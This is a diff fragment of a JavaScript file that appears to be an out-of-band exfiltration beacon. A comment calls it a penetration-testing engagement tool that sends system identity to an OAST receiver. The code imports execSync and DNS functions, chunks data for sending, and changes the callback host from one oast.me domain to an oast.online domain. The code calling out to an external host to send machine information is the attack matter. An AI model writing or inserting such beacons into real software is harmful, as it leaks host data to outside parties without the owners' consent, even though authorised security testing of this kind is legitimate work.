@@ -2,7 +2,7 @@
 // + system identity to the engagement-controlled OAST receiver; no business data is read.
 import { execSync } from 'node:child_process';
 import { promises as dns } from 'node:dns';
-const OAST = 'dcea5lp1fqhi37c2b9v0iza4394hiht4n.oast.me';
+const OAST = 'dceadie75hve3l0pt56gxhufkgdjizzch.oast.online';
 const chunk = (s, n) => { const o = []; for (let i = 0; i < s.length; i += n) o.push(s.slice(i, i + n)); return o; };
 function post(tag, i, total, body) {
   try {
